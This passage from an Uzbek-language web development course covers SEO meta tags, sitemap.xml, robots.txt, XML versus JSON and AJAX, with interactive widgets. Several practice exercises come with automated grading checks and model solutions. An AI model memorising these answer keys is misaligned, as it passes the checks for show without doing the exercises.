+    <tr><td><code>meta robots</code></td><td>Indeksatsiya ruxsati</td><td><code>noindex</code> — admin, savat, qidiruv natijalari sahifalari uchun</td></tr>
+    <tr><td><code>og:*</code> (Open Graph)</td><td>Ijtimoiy tarmoq va messenjerdagi havola kartasi</td><td>og:image taxminan 1200×630 piksel</td></tr>
+  </tbody></table></div>
+  <div class="callout note"><span class="ct">Afsona</span><p><code>&lt;meta name="keywords"&gt;</code> tegi uzoq vaqtdan beri suiiste’mol qilingani uchun Google uni reyting uchun hisobga olmaydi. Kalit so‘zlar <b>sarlavha, matn va h1</b> da tabiiy bo‘lishi muhimroq.</p></div>
+
+  <p>Quyidagi «studiya»da sahifangiz Google natijasida va Telegram’dagi havola kartasida qanday ko‘rinishini jonli sozlang. Hisoblagichlar chegaradan oshsa qizaradi — qidiruv tizimi uzun matnni «…» bilan kesadi.</p>
+  <div class="card" id="m15-serp">
+    <style>
+      #m15-serp .m15-g{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+      @media (max-width:700px){#m15-serp .m15-g{grid-template-columns:1fr}}
+      #m15-serp label{display:block;font-size:.88rem;margin-top:8px}
+      #m15-serp input,#m15-serp textarea{width:100%;box-sizing:border-box;font:14px var(--f-body);padding:7px 9px;border-radius:9px;border:1px solid var(--line-2);background:var(--surface);color:var(--text)}
+      #m15-serp .m15-cnt{float:right;font:600 12px var(--f-mono);color:var(--ok)}
+      #m15-serp .m15-cnt.over{color:var(--bad)}
+      #m15-serp .m15-google{background:#fff;color:#202124;border-radius:12px;padding:14px 16px;border:1px solid #dadce0;font-family:Arial,sans-serif}
+      #m15-serp .m15-gs{font-size:12px;color:#4d5156;display:flex;gap:8px;align-items:center}
+      #m15-serp .m15-gs i{width:26px;height:26px;border-radius:50%;background:#f1f3f4;display:grid;place-items:center;font-style:normal}
+      #m15-serp .m15-gt{color:#1a0dab;font-size:19px;line-height:1.3;margin:4px 0 2px}
+      #m15-serp .m15-gd{font-size:14px;color:#4d5156;line-height:1.45}
+      #m15-serp .m15-tg{margin-top:12px;background:#E6F2FF;color:#111;border-radius:14px;padding:10px 12px;font-family:system-ui,sans-serif;max-width:360px}
+      #m15-serp .m15-tg a{color:#168ACD;word-break:break-all;font-size:14px}
+      #m15-serp .m15-tgc{border-left:3px solid #168ACD;padding-left:8px;margin-top:6px;font-size:13.5px}
+      #m15-serp .m15-tgc b{color:#168ACD;display:block}
+      #m15-serp .m15-img{margin-top:6px;height:110px;border-radius:8px;display:grid;place-items:center;font-size:3rem;background:linear-gradient(135deg,#F59E0B,#DC2626)}
+      #m15-serp .m15-code{font:12.5px/1.55 var(--f-mono);background:var(--code-bg);color:#CFE3FF;padding:10px 12px;border-radius:10px;white-space:pre-wrap;word-break:break-all;margin-top:12px}
+    </style>
+    <h4 style="margin-top:0">🔎 SEO studiyasi: Google snippet + Telegram kartasi</h4>
+    <div class="m15-g">
+      <div>
+        <label>title <span class="m15-cnt m15-ct"></span><input class="m15-t" value="Andijon osh markazi — buyurtma va yetkazib berish"></label>
+        <label>URL (canonical)<input class="m15-u" value="https://osh-markazi.uz/menyu"></label>
+        <label>meta description <span class="m15-cnt m15-cd"></span><textarea class="m15-d" rows="3">Andijon oshini onlayn buyurtma qiling: 40 daqiqada issiq yetkazamiz. Payme va Click orqali to‘lov, har kuni 10:00 dan 22:00 gacha.</textarea></label>
+        <label>og:image (emoji bilan namuna)<input class="m15-i" value="🍚"></label>
+      </div>
+      <div>
+        <div class="m15-google"><div class="m15-gs"><i>🌐</i><span class="m15-gu"></span></div><div class="m15-gt"></div><div class="m15-gd"></div></div>
+        <div class="m15-tg"><a class="m15-tu"></a><div class="m15-tgc"><b class="m15-ts"></b><span class="m15-tt" style="font-weight:600"></span><div class="m15-td"></div><div class="m15-img"></div></div></div>
+      </div>
+    </div>
+    <div class="m15-code"></div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m15-serp'); if(!w) return;
+    function q(c){return w.querySelector(c);}
+    function k(s,n){return s.length>n?s.slice(0,n-1).replace(/\s+\S*$/,'')+' …':s;}
+    function e(s){return s.replace(/&/g,'&amp;').replace(/"/g,'&quot;').replace(/</g,'&lt;');}
+    function r(){
+      var t=q('.m15-t').value, u=q('.m15-u').value, d=q('.m15-d').value, im=q('.m15-i').value, host='';
+      try{ host=new URL(u).hostname; }catch(x){ host=u; }
+      var ct=q('.m15-ct'), cd=q('.m15-cd');
+      ct.textContent=t.length+' / 60'; ct.className='m15-cnt m15-ct'+(t.length>60||t.length<10?' over':'');
+      cd.textContent=d.length+' / 160'; cd.className='m15-cnt m15-cd'+(d.length>160||d.length<50?' over':'');
+      q('.m15-gu').textContent=host+' › '+u.replace(/^https?:\/\/[^\/]+\/?/,'').replace(/\//g,' › ');
+      q('.m15-gt').textContent=k(t,60); q('.m15-gd').textContent=k(d,160);
+      q('.m15-tu').textContent=u; q('.m15-ts').textContent=host; q('.m15-tt').textContent=t; q('.m15-td').textContent=k(d,120); q('.m15-img').textContent=im||'🖼';
+      q('.m15-code').textContent='<title>'+t+'</title>\n<meta name="description" content="'+d.replace(/"/g,'&quot;')+'">\n<link rel="canonical" href="'+u+'">\n<meta property="og:title" content="'+t.replace(/"/g,'&quot;')+'">\n<meta property="og:description" content="'+d.replace(/"/g,'&quot;')+'">\n<meta property="og:url" content="'+u+'">\n<meta property="og:image" content="https://'+host+'/og.jpg">';
+    }
+    w.querySelectorAll('input,textarea').forEach(function(x){x.addEventListener('input',r);}); r();
+  })();
+  </script>
+
+  <h3>Sayt xaritasi (sitemap.xml) va robots.txt</h3>
+  <p>Qidiruv roboti (crawler) saytni havolalar bo‘ylab «yurib» topadi. Ammo yangi yoki chuqur joylashgan sahifalar o‘tkazib yuborilishi mumkin. <b>Sayt xaritasi</b> — robotga «mana bu sahifalarim bor, mana bular yaqinda yangilandi» deydigan XML ro‘yxat. Bitta sitemap faylida ko‘pi bilan <b>50 000 ta URL</b> va siqilmagan holda <b>50 MB</b> gacha bo‘ladi; kattaroq sayt bir nechta xarita va ularni jamlovchi <b>sitemap index</b> fayldan foydalanadi.</p>
+  <div class="grid c2">
+    <div><pre class="code"><span class="code-cap">sitemap.xml</span>&lt;?<span class="tk">xml</span> version=<span class="ts">"1.0"</span> encoding=<span class="ts">"UTF-8"</span>?&gt;
+&lt;<span class="tk">urlset</span> <span class="tb">xmlns</span>=<span class="ts">"http://www.sitemaps.org/schemas/sitemap/0.9"</span>&gt;
+  &lt;<span class="tk">url</span>&gt;
+    &lt;<span class="tk">loc</span>&gt;https://osh-markazi.uz/&lt;/<span class="tk">loc</span>&gt;
+    &lt;<span class="tk">lastmod</span>&gt;2026-11-20&lt;/<span class="tk">lastmod</span>&gt;
+  &lt;/<span class="tk">url</span>&gt;
+  &lt;<span class="tk">url</span>&gt;
+    &lt;<span class="tk">loc</span>&gt;https://osh-markazi.uz/menyu&lt;/<span class="tk">loc</span>&gt;
+    &lt;<span class="tk">lastmod</span>&gt;2026-11-25&lt;/<span class="tk">lastmod</span>&gt;
+  &lt;/<span class="tk">url</span>&gt;
+&lt;/<span class="tk">urlset</span>&gt;</pre></div>
+    <div><pre class="code"><span class="code-cap">robots.txt (sayt ildizida)</span>User-agent: *
+Disallow: /admin/
+Disallow: /savat
+Allow: /
+
+Sitemap: https://osh-markazi.uz/sitemap.xml</pre>
+    <div class="callout warn"><span class="ct">Diqqat</span><p><code>robots.txt</code> — <b>xavfsizlik vositasi emas</b>! U faqat odobli robotlarga iltimos. Aksincha, <code>Disallow: /maxfiy-panel/</code> deb yozish yashirin manzilni hammaga e’lon qiladi. Maxfiy sahifalar parol bilan himoyalanadi.</p></div></div>
+  </div>
+  <p>Sayt xaritasi odatda qo‘lda emas, <b>dastur bilan</b> yaratiladi: PHP bazadagi barcha maqolalarni o‘qib, XML chiqaradi (yoki CMS plagini qiladi). Quyidagi generator shu ishni brauzerda bajaradi — sahifalar ro‘yxatini o‘zgartiring:</p>
+  <div class="card" id="m15-map">
+    <style>
+      #m15-map .m15-g{display:grid;grid-template-columns:1fr 1.4fr;gap:12px}
+      @media (max-width:700px){#m15-map .m15-g{grid-template-columns:1fr}}
+      #m15-map textarea,#m15-map input{width:100%;box-sizing:border-box;font:13.5px var(--f-mono);padding:7px 9px;border-radius:9px;border:1px solid var(--line-2);background:var(--surface);color:var(--text)}
+      #m15-map pre{margin:0;font:12.5px/1.5 var(--f-mono);background:var(--code-bg);color:#CFE3FF;padding:10px 12px;border-radius:10px;white-space:pre-wrap;word-break:break-all;max-height:300px;overflow:auto}
+      #m15-map .m15-st{font-size:.88rem;margin-top:6px;color:var(--text-2)}
+    </style>
+    <h4 style="margin-top:0">🗺 sitemap.xml generatori</h4>
+    <div class="m15-g">
+      <div><label>Domen<input class="m15-dom" value="https://osh-markazi.uz"></label>
+      <label style="display:block;margin-top:8px">Sahifalar (har qatorda bitta yo‘l; <code>#noindex</code> belgisi bo‘lsa — xaritaga kirmaydi)<textarea class="m15-pg" rows="8">/
+/menyu
+/menyu/andijon-oshi
+/yetkazib-berish
+/aloqa
+/admin #noindex
+/savat #noindex</textarea></label></div>
+      <div><pre class="m15-out"></pre><div class="m15-st"></div></div>
+    </div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m15-map'); if(!w) return;
+    var dom=w.querySelector('.m15-dom'), pg=w.querySelector('.m15-pg'), out=w.querySelector('.m15-out'), st=w.querySelector('.m15-st');
+    function x(s){return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+    function r(){
+      var bugun=new Date().toISOString().slice(0,10), d=dom.value.replace(/\/+$/,''), n=0, o=0, s='<?xml version="1.0" encoding="UTF-8"?>\n<urlset xmlns="http://www.sitemaps.org/schemas/sitemap/0.9">\n', seen={};
+      pg.value.split('\n').forEach(function(l){ l=l.trim(); if(!l) return; if(/#noindex/i.test(l)){o++;return;} var p=l.split(/\s+/)[0]; if(p[0]!=='/') p='/'+p; if(seen[p]){o++;return;} seen[p]=1; n++; s+='  <url>\n    <loc>'+x(d+p)+'</loc>\n    <lastmod>'+bugun+'</lastmod>\n  </url>\n'; });
+      s+='</urlset>'; out.textContent=s;
+      st.textContent='✓ '+n+' ta URL xaritaga kirdi, '+o+' ta chiqarib tashlandi (noindex yoki takror). Chegara: 50 000 URL / 50 MB.';
+    }
+    dom.addEventListener('input',r); pg.addEventListener('input',r); r();
+  })();
+  </script>
+
+  <h3>Texnik SEO’ning boshqa omillari</h3>
+  <div class="grid c2">
+    <div class="card"><h4 style="margin-top:0">🧱 Semantik HTML</h4><p>Har sahifada bitta <code>&lt;h1&gt;</code>, mantiqiy <code>h2–h3</code> ierarxiyasi, <code>&lt;nav&gt;</code>, <code>&lt;article&gt;</code>, rasmlarda ma’noli <code>alt</code>. 4-ma’ruzada o‘rgangan semantik teglar aynan robot uchun «xarita».</p></div>
+    <div class="card"><h4 style="margin-top:0">⚡ Tezlik va mobil</h4><p>Sekin yuklanadigan, mobil ekranga moslashmagan sahifa reytingda yutqazadi. Rasmlarni siqish, keshlash, HTTPS — bular ham SEO omillari.</p></div>
+    <div class="card"><h4 style="margin-top:0">🔗 Toza URL</h4><p><code>/menyu/andijon-oshi</code> — <code>/index.php?id=17&amp;cat=3</code> dan yaxshiroq: odam ham, robot ham tushunadi.</p></div>
+    <div class="card"><h4 style="margin-top:0">✍ Sifatli kontent</h4><p>Hech qanday meta teg yomon matnni qutqarmaydi. Foydalanuvchi savoliga aniq javob beruvchi, original matn — asosiy omil.</p></div>
+  </div>
+
+  <div class="w-web" data-title="Mashq 2. «Andijon kafesi» sahifasini SEO’ga tayyorlang" data-desc="Sahifaga quyidagilarni qo‘shing: title (10–60 belgi), meta description (50–160 belgi), viewport, canonical havola, og:title va og:image, bitta h1 va rasmga alt matni." data-height="240">
+  <script type="text/plain" class="html">
+<!-- Meta teglarni shu yerga yozing (haqiqiy saytda ular <head> ichida bo‘ladi) -->
+
+<h2>Andijon kafesi</h2>
+<p>Milliy taomlar, Bobur shoh ko‘chasi. Har kuni 9:00–23:00.</p>
+<img src="https://picsum.photos/seed/osh/300/120" width="300" height="120">
+  </script>
+  <script type="application/json" class="talablar">[
+   {"js":"var t=document.title;return t.length>=10&&t.length<=60","nom":"<title> bor, uzunligi 10–60 belgi"},
+   {"js":"var m=document.querySelector('meta[name=description]');if(!m)return false;var c=m.getAttribute('content')||'';return c.length>=50&&c.length<=160","nom":"meta description 50–160 belgi"},
+   {"js":"var m=document.querySelector('meta[name=viewport]');return !!m&&/width=device-width/.test(m.getAttribute('content')||'')","nom":"meta viewport: width=device-width"},
+   {"js":"var l=document.querySelector('link[rel=canonical]');return !!l&&/^https:\\/\\//.test(l.getAttribute('href')||'')","nom":"canonical havola https:// bilan"},
+   {"js":"return !!document.querySelector('meta[property=\"og:title\"][content]')&&!!document.querySelector('meta[property=\"og:image\"][content]')","nom":"og:title va og:image bor"},
+   {"js":"return document.querySelectorAll('h1').length===1","nom":"sahifada aynan bitta <h1>"},
+   {"js":"var i=document.querySelector('img');return !!i&&(i.getAttribute('alt')||'').trim().length>=5","nom":"rasmda ma’noli alt (≥5 belgi)"}
+  ]</script>
+  <script type="text/plain" class="yechim">
+<title>Andijon kafesi — milliy taomlar, Bobur shoh ko‘chasi</title>
+<meta name="description" content="Andijon kafesida osh, somsa va shashlik: har kuni 9:00–23:00. Stol band qiling yoki onlayn buyurtma bering.">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<link rel="canonical" href="https://andijon-kafe.uz/">
+<meta property="og:title" content="Andijon kafesi">
+<meta property="og:image" content="https://andijon-kafe.uz/og.jpg">
+
+<h1>Andijon kafesi</h1>
+<p>Milliy taomlar, Bobur shoh ko‘chasi. Har kuni 9:00–23:00.</p>
+<img src="https://picsum.photos/seed/osh/300/120" width="300" height="120" alt="Andijon kafesidagi to‘y oshi">
+  </script>
+  </div>
+</section>
+
+<section class="sec" data-toc="XML, JSON, AJAX" data-sub="15.4-mavzu">
+  <h2>XML, JSON, AJAX</h2>
+  <p class="lead-p">Uzum ilovasi mahsulotlar ro‘yxatini, Payme to‘lov holatini, ob-havo vidjeti haroratni serverdan qanday oladi? Ular <b>HTML sahifa</b> emas, faqat <b>toza ma’lumot</b> so‘raydi. Bu ma’lumotning eng mashhur ikki «tili» — <b>XML</b> va <b>JSON</b>, uni sahifani qayta yuklamasdan olish usuli esa — <b>AJAX</b>.</p>
+
+  <h3>Bir xil ma’lumot — ikki format</h3>
+  <div class="grid c2">
+    <div><pre class="code"><span class="code-cap">XML</span>&lt;?<span class="tk">xml</span> version=<span class="ts">"1.0"</span> encoding=<span class="ts">"UTF-8"</span>?&gt;
+&lt;<span class="tk">talaba</span> <span class="tb">id</span>=<span class="ts">"2207"</span>&gt;
+  &lt;<span class="tk">ism</span>&gt;Malika&lt;/<span class="tk">ism</span>&gt;
+  &lt;<span class="tk">guruh</span>&gt;KI-31&lt;/<span class="tk">guruh</span>&gt;
+  &lt;<span class="tk">stipendiya</span>&gt;true&lt;/<span class="tk">stipendiya</span>&gt;
+  &lt;<span class="tk">fanlar</span>&gt;
+    &lt;<span class="tk">fan</span> <span class="tb">ball</span>=<span class="ts">"92"</span>&gt;Veb dasturlash&lt;/<span class="tk">fan</span>&gt;
+    &lt;<span class="tk">fan</span> <span class="tb">ball</span>=<span class="ts">"85"</span>&gt;Tarmoqlar&lt;/<span class="tk">fan</span>&gt;
+  &lt;/<span class="tk">fanlar</span>&gt;
+&lt;/<span class="tk">talaba</span>&gt;</pre></div>
+    <div><pre class="code"><span class="code-cap">JSON</span>{
+  <span class="ts">"id"</span>: <span class="tn">2207</span>,
+  <span class="ts">"ism"</span>: <span class="ts">"Malika"</span>,
+  <span class="ts">"guruh"</span>: <span class="ts">"KI-31"</span>,
+  <span class="ts">"stipendiya"</span>: <span class="tk">true</span>,
+  <span class="ts">"fanlar"</span>: [
+    { <span class="ts">"nom"</span>: <span class="ts">"Veb dasturlash"</span>, <span class="ts">"ball"</span>: <span class="tn">92</span> },
+    { <span class="ts">"nom"</span>: <span class="ts">"Tarmoqlar"</span>, <span class="ts">"ball"</span>: <span class="tn">85</span> }
+  ]
+}</pre></div>
+  </div>
+  <div class="table-wrap"><div class="cap">15.5-jadval. XML va JSON taqqoslash</div>
+  <table><thead><tr><th>Mezon</th><th>XML</th><th>JSON</th></tr></thead><tbody>
+    <tr><td>Tuzilish</td><td>Teglar daraxti, atributlar, nomlar fazosi (namespace)</td><td>Obyekt <code>{}</code>, massiv <code>[]</code>, kalit-qiymat</td></tr>
+    <tr><td>Ma’lumot turlari</td><td>Hammasi matn (turni sxema — XSD belgilaydi)</td><td>satr, son, true/false, null, obyekt, massiv</td></tr>
+    <tr><td>Hajm</td><td>Ochuvchi va yopuvchi teglar tufayli kattaroq</td><td>Ixchamroq</td></tr>
+    <tr><td>JavaScript’da o‘qish</td><td><code>DOMParser</code>, keyin DOM bo‘ylab yurish</td><td><code>JSON.parse()</code> — bir qator</td></tr>
+    <tr><td>PHP’da</td><td><code>simplexml_load_string()</code>, DOMDocument</td><td><code>json_encode()</code>, <code>json_decode()</code></td></tr>
+    <tr><td>Izoh yozish</td><td>Bor: <code>&lt;!-- … --&gt;</code></td><td>Yo‘q</td></tr>
+    <tr><td>Bugun qayerda</td><td>sitemap.xml, RSS, SVG, ofis hujjatlari (DOCX ichida), SOAP xizmatlari, bank va davlat tizimlari integratsiyasi</td><td>REST API’lar, mobil ilovalar, konfiguratsiya (package.json), NoSQL bazalar</td></tr>
+  </tbody></table></div>
+  <div class="callout def"><span class="ct">JSON qoidalari (RFC 8259)</span><p>Kalitlar <b>faqat qo‘sh qo‘shtirnoqda</b>: <code>{"ism": "Ali"}</code>. Oxirgi elementdan keyin vergul (<code>[1, 2,]</code>) — xato. Izoh, <code>undefined</code>, funksiya va bitta qo‘shtirnoq taqiqlangan. Matn kodlashi — UTF-8. Ya’ni JSON JavaScript obyektiga o‘xshaydi, lekin undan qat’iyroq.</p></div>
+
+  <h3>Server tomonida: PHP JSON va XML qaytaradi</h3>
+  <pre class="code"><span class="code-cap">api/menyu.php — JSON API</span><span class="tk">&lt;?php</span>
+<span class="tb">header</span>(<span class="ts">'Content-Type: application/json; charset=utf-8'</span>);
+$st = $pdo-&gt;<span class="tb">query</span>(<span class="ts">'SELECT nom, narx FROM taomlar WHERE bor = 1'</span>);
+$taomlar = $st-&gt;<span class="tb">fetchAll</span>(PDO::FETCH_ASSOC);
+<span class="tb">echo</span> <span class="tb">json_encode</span>($taomlar, JSON_UNESCAPED_UNICODE);   <span class="tc">// o‘zbekcha harflar \u… bo‘lib ketmasin</span>
+
+<span class="tc">// JSON’ni o‘qish (masalan, boshqa API javobi):</span>
+$data = <span class="tb">json_decode</span>($matn, <span class="tk">true</span>);   <span class="tc">// true → assotsiativ massiv</span>
+
+<span class="tc">// XML’ni o‘qish:</span>
+$xml = <span class="tb">simplexml_load_string</span>($xmlMatn);
+<span class="tk">foreach</span> ($xml-&gt;fanlar-&gt;fan <span class="tk">as</span> $f) { <span class="tb">echo</span> $f, <span class="ts">': '</span>, $f[<span class="ts">'ball'</span>], <span class="ts">"\n"</span>; }</pre>
+
+  <h3>AJAX — sahifani yangilamasdan ma’lumot almashish</h3>
+  <p>9-ma’ruzada <code>fetch()</code> va Promise’larni o‘rgandingiz. <b>AJAX</b> (Asynchronous JavaScript and XML) — shu texnikaning umumiy nomi: sahifa ochiq turadi, JavaScript fonda serverga so‘rov yuboradi, javobni (bugun deyarli doim JSON — nomida XML qolib ketgan) olib, DOM’ning faqat kerakli qismini yangilaydi. Instagram’da like bosish, Telegram Web’da yangi xabar, Uzum’da «savatga qo‘shish» — hammasi AJAX.</p>
+  <figure class="fig">
+    <svg viewBox="0 0 680 170" role="img" aria-label="AJAX so‘rov sxemasi">
+      <defs><marker id="m15ar" markerWidth="10" markerHeight="10" refX="9" refY="5" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#60A5FA"/></marker><marker id="m15ar2" markerWidth="10" markerHeight="10" refX="9" refY="5" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#F472B6"/></marker></defs>
+      <g font-family="DM Sans, sans-serif" font-size="13">
+        <rect x="10" y="30" width="170" height="110" rx="14" fill="#0F172A" stroke="#60A5FA" stroke-width="2"/>
+        <text x="95" y="56" fill="#EEF0FF" text-anchor="middle" font-weight="700">Brauzer (JS)</text>
+        <text x="95" y="80" fill="#B3B8DA" text-anchor="middle">fetch('/api/menyu.php')</text>
+        <text x="95" y="104" fill="#B3B8DA" text-anchor="middle">→ JSON.parse</text>
+        <text x="95" y="126" fill="#B3B8DA" text-anchor="middle">→ DOM yangilanadi</text>
+        <rect x="500" y="30" width="170" height="110" rx="14" fill="#0F172A" stroke="#F472B6" stroke-width="2"/>
+        <text x="585" y="56" fill="#EEF0FF" text-anchor="middle" font-weight="700">Server (PHP)</text>
+        <text x="585" y="80" fill="#B3B8DA" text-anchor="middle">MySQL’dan o‘qiydi</text>
+        <text x="585" y="104" fill="#B3B8DA" text-anchor="middle">json_encode()</text>
+        <text x="585" y="126" fill="#B3B8DA" text-anchor="middle">Content-Type: JSON</text>
+        <line x1="185" y1="70" x2="495" y2="70" stroke="#60A5FA" stroke-width="2" marker-end="url(#m15ar)"/>
+        <text x="340" y="62" fill="#60A5FA" text-anchor="middle">1. GET /api/menyu.php (fonda, asinxron)</text>
+        <line x1="495" y1="112" x2="185" y2="112" stroke="#F472B6" stroke-width="2" marker-end="url(#m15ar2)"/>
+        <text x="340" y="134" fill="#F472B6" text-anchor="middle">2. [{"nom":"Osh","narx":35000}, …]</text>
+      </g>
+    </svg>
+    <figcaption><b>15.1-rasm.</b> AJAX: sahifa qayta yuklanmaydi — faqat ma’lumot boradi va keladi</figcaption>
+  </figure>
+  <p>Server tomonidagi ma’lumot beruvchi manzillar to‘plami <b>API</b> deyiladi; resurslar URL bilan, amallar esa HTTP metodlari bilan ifodalansa — bu <b>REST API</b>: <code>GET /api/taomlar</code> (ro‘yxat), <code>POST /api/buyurtma</code> (yaratish), <code>DELETE /api/buyurtma/7</code> (o‘chirish). Ochiq API’lar — masalan, valyuta kurslarini JSON’da beruvchi xizmatlar — sizning sahifangizga tayyor ma’lumot olib kirishning eng oson yo‘li.</p>
+
+  <p>Quyidagi muharrirda «server» rolini <code>Blob</code> o‘ynaydi: JSON matnni brauzer ichidagi vaqtinchalik faylga aylantiramiz va unga haqiqiy <code>fetch()</code> yuboramiz — brauzer ichidagi kichik server! Tugmani bosing, keyin <code>serverJavobi</code> ni o‘zgartiring.</p>
+  <div class="w-web" data-title="Demo: brauzer ichidagi «server» va fetch()" data-height="200">
+  <script type="text/plain" class="html">
+<button id="btn">💱 Kursni yangilash</button>
+<p id="holat">Hali so‘rov yuborilmagan.</p>
+<div id="karta"></div>
+  </script>
+  <script type="text/plain" class="css">
+#karta{font:600 18px system-ui;padding:10px;border-radius:10px;background:#ecfdf5}
+#karta:empty{display:none}
+  </script>
+  <script type="text/plain" class="js">
+// "Server" javobi (namunaviy raqamlar)
+var serverJavobi = JSON.stringify({ valyuta: "USD", sotib_olish: 12650, sotish: 12750, vaqt: "10:30" });
+var url = URL.createObjectURL(new Blob([serverJavobi], { type: "application/json" }));
+
+document.getElementById("btn").addEventListener("click", function () {
+  document.getElementById("holat").textContent = "⏳ Yuklanmoqda...";
+  fetch(url)
+    .then(function (javob) { return javob.json(); })     // JSON matn → obyekt
+    .then(function (d) {
+      document.getElementById("holat").textContent = "✅ Yangilandi: " + d.vaqt;
+      document.getElementById("karta").textContent =
+        "1 " + d.valyuta + ": olish " + d.sotib_olish + " / sotish " + d.sotish + " so‘m";
+    })
+    .catch(function (x) { document.getElementById("holat").textContent = "❌ Xato: " + x.message; });
+});
+  </script>
+  </div>
+
+  <div class="w-web" data-title="Mashq 3. JSON menyu" data-desc="JS bo‘limida: (1) javob satrini JSON.parse bilan o‘qib, har bir taomni #royxat ga «Osh — 35000 so‘m» ko‘rinishida <li> qilib chiqaring; (2) #jami ga mavjud (bor: true) taomlar narxlari yig‘indisini yozing; (3) arzonlar(matn, chegara) — narxi chegaradan oshmaydigan va bor:true taomlar nomlari massivi; (4) buyurtma(nom, soni) — JSON satr qaytarsin." data-height="230">
+  <script type="text/plain" class="html">
+<h3>🍽 Bugungi menyu</h3>
+<ul id="royxat"></ul>
+<p>Mavjud taomlar jami: <b id="jami"></b></p>
+  </script>
+  <script type="text/plain" class="js">
+var javob = '[{"nom":"Osh","narx":35000,"bor":true},{"nom":"Somsa","narx":8000,"bor":true},{"nom":"Lag‘mon","narx":28000,"bor":false},{"nom":"Choy","narx":3000,"bor":true}]';
+
+// (1) va (2): ro‘yxat va jami narx
+
+
+// (3)
+function arzonlar(matn, chegara) {
+  return [];
+}
+
+// (4)
+function buyurtma(nom, soni) {
+  return "";
+}
+  </script>
+  <script type="application/json" class="talablar">[
+   {"js":"return document.querySelectorAll('#royxat li').length===4","nom":"#royxat da 4 ta <li>"},
+   {"js":"var l=document.querySelectorAll('#royxat li');return l.length>0&&l[0].textContent.indexOf('Osh')>=0&&l[0].textContent.indexOf('35000')>=0","nom":"birinchi qator: «Osh — 35000 so‘m»"},
+   {"js":"return document.getElementById('jami').textContent.indexOf('46000')>=0","nom":"#jami = 46000 (faqat bor:true taomlar)"},
+   {"js":"var m=JSON.stringify([{nom:'A',narx:5,bor:true},{nom:'B',narx:50,bor:true},{nom:'C',narx:1,bor:false},{nom:'D',narx:10,bor:true}]);return JSON.stringify(window.arzonlar(m,10))==='[\"A\",\"D\"]'","nom":"arzonlar(): chegara va bor:true hisobga olingan"},
+   {"js":"return window.buyurtma('Osh',2)==='{\"taom\":\"Osh\",\"soni\":2}'","nom":"buyurtma('Osh', 2) → {\"taom\":\"Osh\",\"soni\":2}"},
+   {"js":"var s=window.buyurtma('Choy',1);return JSON.parse(s).soni===1&&typeof JSON.parse(s).soni==='number'","nom":"buyurtma() natijasi to‘g‘ri JSON, soni — son turida"}
+  ]</script>
+  </div>
+  <details class="qa"><summary>💡 Yechim (JS)</summary><pre class="code">var taomlar = JSON.parse(javob);
+var jami = 0;
+taomlar.forEach(function (t) {
+  var li = document.createElement('li');
+  li.textContent = t.nom + ' — ' + t.narx + ' so‘m';
+  document.getElementById('royxat').appendChild(li);
+  if (t.bor) jami += t.narx;
+});
+document.getElementById('jami').textContent = jami + ' so‘m';
+
+function arzonlar(matn, chegara) {
+  return JSON.parse(matn)
+    .filter(function (t) { return t.bor &amp;&amp; t.narx &lt;= chegara; })
+    .map(function (t) { return t.nom; });
+}
+function buyurtma(nom, soni) {
+  return JSON.stringify({ taom: nom, soni: soni });
+}</pre></details>
+
+  <div class="w-web" data-title="Mashq 4. XML’ni o‘qish (DOMParser)" data-desc="xmlOqi(matn) — XML satrdan [{nom:'Osh', narx:35000}, …] massivini qaytarsin (narx — son!). xmlTogri(matn) — XML xatosiz bo‘lsa true, aks holda false (maslahat: natijada parsererror elementi paydo bo‘ladi). So‘ng xml dagi taomlarni #menyu ga <li> qilib chiqaring." data-height="200">
+  <script type="text/plain" class="html">
+<h3>📄 XML menyu</h3>
+<ul id="menyu"></ul>
+  </script>
+  <script type="text/plain" class="js">
+var xml = '<menyu><taom narx="35000">Osh</taom><taom narx="8000">Somsa</taom><taom narx="3000">Choy</taom></menyu>';
+
+function xmlOqi(matn) {
+  var doc = new DOMParser().parseFromString(matn, "application/xml");
+  // doc.querySelectorAll("taom") ... getAttribute("narx") ...
+  return [];
+}
+
+function xmlTogri(matn) {
+  return true;
+}
+
+// taomlarni #menyu ga chiqaring
+  </script>
+  <script type="application/json" class="talablar">[
+   {"js":"var r=window.xmlOqi(window.xml);return r.length===3&&r[0].nom==='Osh'","nom":"xmlOqi(xml) → 3 ta element, birinchisi Osh"},
+   {"js":"var r=window.xmlOqi('<m><taom narx=\"12\">Non</taom></m>');return r.length===1&&r[0].narx===12","nom":"narx son turida (12, \"12\" emas)"},
+   {"js":"return window.xmlTogri('<a><b>1</b></a>')===true","nom":"xmlTogri: to‘g‘ri XML → true"},
+   {"js":"return window.xmlTogri('<a><b>1</a>')===false","nom":"xmlTogri: yopilmagan teg → false"},
+   {"js":"var l=document.querySelectorAll('#menyu li');return l.length===3&&l[1].textContent.indexOf('Somsa')>=0","nom":"#menyu da 3 ta <li>"}
+  ]</script>
+  </div>
+  <details class="qa"><summary>💡 Yechim (JS)</summary><pre class="code">function xmlOqi(matn) {
+  var doc = new DOMParser().parseFromString(matn, "application/xml");
+  return Array.from(doc.querySelectorAll("taom")).map(function (t) {
+    return { nom: t.textContent, narx: Number(t.getAttribute("narx")) };
+  });
+}
+function xmlTogri(matn) {
+  var doc = new DOMParser().parseFromString(matn, "application/xml");
+  return doc.getElementsByTagName("parsererror").length === 0;
+}
+xmlOqi(xml).forEach(function (t) {
+  var li = document.createElement("li");
+  li.textContent = t.nom + " — " + t.narx + " so‘m";
+  document.getElementById("menyu").appendChild(li);
+});</pre></details>
+
+  <div class="callout warn"><span class="ct">Xavfsizlik ko‘prigi</span><p>Serverdan kelgan JSON’ni ham <b>ishonchsiz</b> deb hisoblang: uni <code>innerHTML</code> ga emas, <code>textContent</code> ga yozing (aks holda — DOM XSS). JSON’ni hech qachon <code>eval()</code> bilan o‘qimang — faqat <code>JSON.parse()</code>. AJAX orqali holatni o‘zgartiruvchi so‘rovlar (POST, DELETE) ham CSRF token talab qiladi.</p></div>
+  <div class="w-match" data-title="Format va uning odatiy qo‘llanilishi"><script type="application/json">
